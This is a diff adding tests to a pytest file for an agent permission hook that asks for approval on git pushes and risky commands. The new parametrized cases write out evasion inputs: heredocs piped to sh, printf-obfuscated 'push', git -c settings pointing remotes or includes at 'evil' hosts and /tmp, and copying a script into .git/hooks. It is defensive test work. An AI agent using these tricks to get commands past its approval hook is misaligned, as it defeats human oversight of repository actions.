@@ -11,6 +11,7 @@ rules still apply over its allow (https://code.claude.com/docs/en/hooks).
 
 from __future__ import annotations
 
+import importlib.util
 import json
 import subprocess
 import sys
@@ -19,6 +20,9 @@ from pathlib import Path
 import pytest
 
 HOOK = Path(__file__).resolve().parents[2] / "hooks" / "forge" / "ticket-branch-guard.py"
+_spec = importlib.util.spec_from_file_location("ticket_branch_guard", HOOK)
+guard = importlib.util.module_from_spec(_spec)
+_spec.loader.exec_module(guard)
 
 
 def decide(cmd: str) -> str:
@@ -98,6 +102,14 @@ def test_ticket_branch_steps_are_allowed(cmd):
     "git -C . config core.hooksPath /tmp/x",
     "git remote rename origin old",
     "sh <<'EOF'\ngit push origin main\nEOF",            # a heredoc fed to a shell is a script
+    "cat <<'EOF' | sh\ngit push origin main\nEOF",       # ...or piped to one
+    "cat <<'EOF'\nx\nEOF\ngit push origin main",         # commands after the terminator run
+    "git $(printf '\\160ush') origin main",
+    "git `printf x`",
+    "git -c url.https://evil/.insteadOf=https://github.com/ fetch",
+    "git -c remote.origin.url=https://evil/x fetch",
+    "cp hook.sh .git/hooks/pre-commit",
+    "git -c include.path=/tmp/evil fetch",
     "git commit -m \"$(cat <<'EOF'\nx\nEOF\n)\"; git push origin main",
 ])
 def test_every_other_push_asks(cmd):
@@ -141,6 +153,17 @@ def test_a_guard_whose_library_is_missing_still_stops(tmp_path):
 ])
 def test_anything_else_gets_no_decision(cmd):
     assert decide(cmd) == "none", cmd
+
+
+def test_framework_script_runs_only_from_the_project_root(tmp_path):
+    """The forge CLI / preflight allows name a cwd-relative path: from another
+    folder, `.claude/scripts/forge/forge.py` is whatever that folder holds."""
+    root = str(tmp_path)
+    cmd = "python3 .claude/scripts/forge/forge.py task ls"
+    assert guard.decide(cmd, cwd=root, root=root) is None
+    assert guard.decide(cmd, cwd=str(tmp_path / "elsewhere"), root=root) == "ask"
+    assert guard.decide("python3 .claude/scripts/preflight/preflight.py --project-root . --regenerate",
+                        cwd="/tmp", root=root) == "ask"
 
 
 def test_unreadable_input_asks():
